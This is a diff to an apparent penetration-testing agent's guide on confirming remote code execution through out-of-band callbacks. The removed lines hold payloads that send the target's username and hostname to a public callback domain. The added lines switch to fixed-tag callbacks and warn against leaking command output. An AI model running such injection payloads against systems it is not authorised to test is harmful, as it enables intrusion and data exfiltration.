@@ -41,18 +41,21 @@ Remote code execution leads to full server control when input reaches code execu
 
 ### OAST
 
-Use `interactsh-client -v` in the sandbox to mint a unique callback
-domain (`*.oast.fun`); substitute it for `attacker.tld` below. Each
-invocation prints inbound DNS/HTTP hits to stdout in real time.
+Get a tagged callback host with `python3 /workspace/.strix/oast/oast.py url rce-<param>`
+(see the `oast_interactsh` skill) and substitute it for `$O` below. A callback
+proves execution; it needs no data from the target. Public OAST servers
+(`oast.fun`, ...) are third parties: send only the fixed tag, never command
+output. Show output in-band (response body, timing, a file you then fetch),
+or only through a self-hosted server the operator set with `STRIX_OAST_SERVER`.
 
 **DNS**
 ```bash
-nslookup $(whoami).xyz.oast.fun
+nslookup rce-proof.$O
 ```
 
 **HTTP**
 ```bash
-curl https://xyz.oast.fun/$(hostname)
+curl https://$O/rce-proof
 ```
 
 ### Output-Based
